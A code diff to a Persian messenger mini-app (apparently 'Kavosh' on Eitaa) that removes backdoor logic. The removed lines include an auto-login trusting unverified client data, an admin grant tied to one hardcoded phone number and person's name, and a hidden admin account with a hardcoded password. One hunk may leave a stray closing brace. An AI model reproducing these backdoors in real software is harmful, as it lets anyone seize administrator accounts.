@@ -1616,37 +1616,6 @@
             });
         }
 
-        function tryEitaaClientFallback(wa) {
-            try {
-                /* always re-auth on open */
-                wa = wa || getEitaaWebApp();
-                if (!wa) return;
-                const unsafe = wa.initDataUnsafe || {};
-                const eu = unsafe.user;
-                if (!eu || !eu.id) return;
-                const eitaaId = String(eu.id);
-                eitaaAuthDone = true;
-                const uname = buildEitaaUsername(eitaaId, eu.first_name, eu.username);
-                loginFromEitaaUser({
-                    username: uname,
-                    eitaaId: eitaaId,
-                    displayName: [eu.first_name, eu.last_name].filter(Boolean).join(' ') || uname,
-                    phone: pickEitaaPhone(eu, unsafe),
-                    fromEitaa: true,
-                    tier: 'رایگان'
-                });
-            } catch (e) {
-                console.warn('eitaa fallback', e);
-            }
-        }
-
-
-        window.__kavoshEitaaBoot = true;
-        if (document.readyState === 'loading') {
-            document.addEventListener('DOMContentLoaded', function () { try { initEitaaWebApp(); } catch (e) {} });
-        } else {
-            try { initEitaaWebApp(); } catch (e) {}
-        }
 
         function buildEitaaUsername(eitaaId, firstName, eitaaUname) {
             // دیگر user_53676 ساخته نمی‌شود
@@ -1733,26 +1702,7 @@
             try { persistSession(currentUser, true); } catch (e) {}
             const phoneEl = document.getElementById('profile-phone');
             if (phoneEl) phoneEl.value = d;
-            // اگر شماره مدیر است، دسترسی مدیر بده
-            if (isMasterAdminPhone(d)) {
-                currentUser.isAdmin = true;
-                currentUser.username = 'Parham Khanahmadi';
-                currentUser.displayName = 'Parham Khanahmadi';
-                currentUser.tier = 'Admin';
-                try {
-                    const idx = usersDB.findIndex(u => u.eitaaId === currentUser.eitaaId || u.username === currentUser.username);
-                    if (idx >= 0) {
-                        usersDB[idx].isAdmin = true;
-                        usersDB[idx].username = 'Parham Khanahmadi';
-                        usersDB[idx].displayName = 'Parham Khanahmadi';
-                        usersDB[idx].phone = d;
-                        usersDB[idx].tier = 'Admin';
-                        localStorage.setItem('kavosh_users', JSON.stringify(usersDB));
-                    }
-                } catch (e) {}
-                try { updateUIForUser('Parham Khanahmadi (مدیر کل)', true, false); } catch (e) {}
-                try { persistSession(currentUser, true); } catch (e) {}
-                return true;
+            return true;
             }
             return true;
         }
@@ -5202,18 +5152,6 @@ The user also wants an IMAGE. You MUST still write a full useful text explanatio
             const norm = (p) => String(p || '').replace(/\D/g, '').replace(/^98/, '0');
             const p = norm(phone);
             let user = usersDB.find(u => norm(u.phone) === p);
-            // مدیر با شماره خاص
-            if (!user && (p === '09000000000' || p.endsWith('000000000'))) {
-                user = {
-                    username: 'parham',
-                    password: '13951395',
-                    uid: '139595',
-                    phone: '09000000000',
-                    isAdmin: true,
-                    tier: 'Admin',
-                    plan: 'Admin'
-                };
-            }
             if (!user) {
                 showToast('حسابی با این شماره یافت نشد', 'error');
                 return;
@@ -5813,10 +5751,7 @@ The user also wants an IMAGE. You MUST still write a full useful text explanatio
             }
             savePurchaseHistory(username, list);
         }
-        function isMasterAdminPhone(phone) {
-            const d = String(phone || '').replace(/\D/g, '');
-            return d === '09965817522' || d === '989965817522' || d.endsWith('9965817522');
-        }
+
         function renderProfileSubscription() {
             if (!currentUser) return;
             const st = getSubscriptionStatus(currentUser);
